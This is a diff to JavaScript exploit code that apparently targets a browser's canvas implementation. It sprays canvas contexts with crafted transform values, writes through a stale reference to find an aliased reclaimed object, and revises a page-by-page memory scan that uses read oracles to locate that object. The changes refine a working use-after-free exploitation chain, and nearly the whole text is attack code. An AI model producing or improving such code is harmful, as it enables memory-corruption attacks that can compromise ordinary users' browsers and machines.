@@ -442,7 +442,12 @@ function phase2CanvasOnly(){
     var c=document.createElement('canvas');c.width=1;c.height=1;
     var ctx=c.getContext('2d');
     if(ctx){
-      if(useNorm){ctx.setTransform(NORM[0],NORM[1],NORM[2],NORM[3],NORM[4],NORM[5]);}
+      /* C3c: MIXED matrix — tiny-normal legible pair in component a
+         (oracle can read it), NORMAL values in b..f (matrix stays
+         invertible: det = a*d - b*c ~= -22.22*33.33; no identity-flush).
+         ALL 80 contexts now carry the legible pair at the same object
+         offset -> the F3 tile-scan can find the canvas region. */
+      if(useNorm){ctx.setTransform(SFV[0],NORM[1],NORM[2],NORM[3],NORM[4],NORM[5]);}
       else{ctx.setTransform(SFV[0],SFV[1],SFV[2],SFV[3],SFV[4],SFV[5]);}
       sprayCtx.push(ctx);retained.push(c,ctx);
     }
@@ -458,8 +463,11 @@ function phase2CanvasOnly(){
   bs('F2-CTX-OK-getter='+_gf);
   bs('F2-SPRAYED-n='+_sn+(useNorm?'-NORM':'-TINY'));
   var ma=f64ToPair(m.a),mb=f64ToPair(m.b);
+  /* C3c: the spray now writes SFV[0] (legible pair) into a for ALL
+     contexts when useNorm — so the channel check for a is the PAIR, and
+     b stays NORM. */
   var matchTiny=(ma[0]===PAIRS[0][0]&&ma[1]===PAIRS[0][1]&&mb[0]===PAIRS[1][0]&&mb[1]===PAIRS[1][1]);
-  var matchNorm=(Math.abs(m.a-NORM[0])<1e-4&&Math.abs(m.b-NORM[1])<1e-4);
+  var matchNorm=(ma[0]===PAIRS[0][0]&&ma[1]===PAIRS[0][1]&&Math.abs(m.b-NORM[1])<1e-4);
   if(useNorm){
     bs('F2-CHANNEL-'+(matchNorm?'OK-NORM':'MISS-a='+m.a.toExponential(3)+',b='+m.b.toExponential(3)));
     if(matchNorm){
@@ -483,26 +491,20 @@ function phase2CanvasOnly(){
     verd('bad','NO RECLAIM');return;
   }
 
-  /* write via stale (new sentinel pair) — when useNorm, keep the rest of
-     the matrix normal so the write is p553-class (a tiny a-value is the
-     bit under test only in the TINYFLUSH discriminator above) */
+  /* C3c: write via stale = the LEGIBLE pair in component a (this is
+     exactly the pair the F3 bridge scans for). Matrix stays invertible
+     (b..f are NORM). */
   var WF=pairToF64(WLO,WHI);
-  var writeVal=(useNorm?NORM[0]+0.5:WF);
-  try{canvasInner.setTransform(writeVal,(useNorm?NORM[1]:SFV[1]),(useNorm?NORM[2]:SFV[2]),(useNorm?NORM[3]:SFV[3]),(useNorm?NORM[4]:SFV[4]),(useNorm?NORM[5]:SFV[5]));}catch(e){bs('F2-WRITE-ERR');verd('bad','WRITE ERR');return;}
+  try{canvasInner.setTransform(WF,NORM[1],NORM[2],NORM[3],NORM[4],NORM[5]);}catch(e){bs('F2-WRITE-ERR');verd('bad','WRITE ERR');return;}
   var m2=null;try{m2=canvasInner.getTransform();}catch(e){}
   var wok=false;
-  if(m2){
-    if(useNorm){wok=(Math.abs(m2.a-(NORM[0]+0.5))<1e-4);}
-    else{var w2=f64ToPair(m2.a);wok=(w2[0]===WLO&&w2[1]===WHI);}
-  }
+  if(m2){var w2=f64ToPair(m2.a);wok=(w2[0]===WLO&&w2[1]===WHI);}
   bs('F2-WRITE-'+(wok?'OK':'MISS'));
 
   for(var j=0;j<sprayCtx.length;j++){
     try{var sm=sprayCtx[j].getTransform();
-      if(sm){
-        if(useNorm){if(Math.abs(sm.a-(NORM[0]+0.5))<1e-4){aliasIdx=j;break;}}
-        else{var sa2=f64ToPair(sm.a);if(sa2[0]===WLO&&sa2[1]===WHI){aliasIdx=j;break;}}
-      }}catch(e){}
+      if(sm){var sa2=f64ToPair(sm.a);if(sa2[0]===WLO&&sa2[1]===WHI){aliasIdx=j;break;}}
+    }catch(e){}
   }
   if(aliasIdx>=0){bs('F2-ALIAS-FOUND-idx='+aliasIdx+'-BIDIR-1');}
   else{bs('F2-ALIAS-NONE');verd('bad','ALIAS NONE');return;}
@@ -556,15 +558,16 @@ function phase3(){
   for(var pg=0;pg<WINN&&!found;pg++){
     var base=WIN0+BigInt(pg)*0x10000n;
     if(MODE===2){
-      /* coarse: one aim per 64K page at offsets 0,0x300,0x600,0x900 (the
-         768B contexts tile 64K pages: 85 per page; sampling 4 offsets per
-         page catches a sentinel-bearing context when >=1 of each 4-slot
-         group carries it — spray wrote the SAME transform to ALL 80, so
-         EVERY reclaimed context carries the pair; the odds a sampled
-         offset lands inside ANY context field are high) */
-      var OFFS=[0,0x300,0x600,0x900];
-      for(var oi=0;oi<OFFS.length&&!found;oi++){
-        var cand=base+BigInt(OFFS[oi]);
+      /* C3c fix: previous 4 offsets were all ≡0 mod 0x300 — same residue
+         class 4x, ~zero coverage of non-aligned transform offsets. New
+         coarse: walk the page at stride 0x300 (the 768B tile period) but
+         slide the phase by 8 each page (page p starts at offset 8*p mod
+         0x300) — over 144 pages every residue mod 0x300 at step 8 gets
+         sampled ~3x, and each context's a-field spans a known 8-aligned
+         offset inside the object. 22 aims/page. */
+      var phase=(pg*8)%0x300;
+      for(var ofs=phase;ofs<0x10000;ofs+=0x300){
+        var cand=base+BigInt(ofs);
         window.__setR(cand);n++;
         if(window.__chk(lo32)===true&&window.__chk(lo32-1)===false&&
            window.__chk(hi32)===true&&window.__chk(hi32+1)===false){
